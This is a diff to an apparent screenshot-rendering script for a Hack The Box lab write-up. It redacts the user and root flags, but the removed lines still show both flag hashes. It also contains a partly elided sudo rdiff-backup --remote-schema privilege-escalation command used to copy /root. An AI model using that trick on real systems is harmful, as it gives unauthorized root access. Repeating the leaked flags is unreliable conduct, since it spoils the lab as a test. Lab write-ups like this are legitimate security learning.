@@ -112,7 +112,7 @@ render("06-decrypt.png", [("# the AAD == nonce detail is the whole puzzle", dec)
 # 07 user — real ssh output
 user = """Warning: Permanently added '10.129.156.254' (ED25519) to the list of known hosts.
 uid=1000(owen) gid=1000(owen) groups=1000(owen)
-a3a6e4e6afd1df7ac6b51f37f341e02a
+REDACTED
 
 $ sudo -l
 User owen may run the following commands on management:
@@ -131,17 +131,17 @@ $ ls /tmp/rb
 rdiff-backup-data
 root.txt
 $ cat /tmp/rb/root.txt
-9135e779550755b75ef5d26188f1f532
+REDACTED
 """
 render("08-root.png", [("rdiff-backup --remote-schema 'sudo ... --restrict-path / #%s' dummy::/root /tmp/rb", root)])
 
 # 09 API — real responses
 api = """$ POST https://labs.hackthebox.com/api/v5/machine/own
-  {"flag":"a3a6e4e6afd1df7ac6b51f37f341e02a","machine_id":981,"difficulty":"user"}
+  {"flag":"REDACTED","machine_id":981,"difficulty":"user"}
 200 {"message":"Management user is now owned.","own_type":"user","success":true}
 
 $ POST https://labs.hackthebox.com/api/v5/machine/own
-  {"flag":"9135e779550755b75ef5d26188f1f532","machine_id":981,"difficulty":"root"}
+  {"flag":"REDACTED","machine_id":981,"difficulty":"root"}
 200 {"message":"Management root is now owned.","own_type":"root",
      "machine_pwned":true,"success":true}
 """
